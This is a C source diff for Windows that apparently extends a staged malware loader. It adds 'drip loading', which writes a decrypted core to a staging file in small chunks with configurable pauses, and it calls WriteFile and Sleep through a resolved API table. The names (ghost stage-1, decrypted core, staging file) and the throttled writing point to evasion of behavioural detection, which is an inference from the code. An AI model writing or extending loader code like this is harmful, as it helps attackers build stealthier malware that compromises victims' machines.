@@ -20,6 +20,15 @@
 
 #define CS_MAX_CORE (192ULL << 20)
 
+/* Drip Loading: Stage-1 writes the decrypted core to its staging file in
+ * small chunks with an optional inter-chunk pause (build-time generated). */
+#ifndef CS_GHOST_DRIP_DELAY_MS
+#define CS_GHOST_DRIP_DELAY_MS 0u
+#endif
+#ifndef CS_GHOST_DRIP_CHUNK_BYTES
+#define CS_GHOST_DRIP_CHUNK_BYTES (64u << 10)
+#endif
+
 static void cs_zero(volatile unsigned char *p, SIZE_T n) {
     while (n--) *p++ = 0;
 }
@@ -91,11 +100,16 @@ static void cs_wide_zero(wchar_t *p, SIZE_T n) {
 
 static int cs_write_all(const ghost_stage1_api_t *api, HANDLE h, const unsigned char *buf, ULONG len) {
     ULONG off = 0;
+    ULONG max_chunk = CS_GHOST_DRIP_CHUNK_BYTES;
+    if (max_chunk == 0 || max_chunk > (16u << 20)) max_chunk = (16u << 20);
     while (off < len) {
         DWORD written = 0;
-        DWORD chunk = len - off > (16u << 20) ? (16u << 20) : (len - off);
+        DWORD chunk = len - off > max_chunk ? max_chunk : (len - off);
         if (!api->WriteFile(h, buf + off, chunk, &written, NULL) || written != chunk) return 0;
         off += written;
+        if (off < len && CS_GHOST_DRIP_DELAY_MS > 0 && api->Sleep) {
+            api->Sleep(CS_GHOST_DRIP_DELAY_MS);
+        }
     }
     return 1;
 }
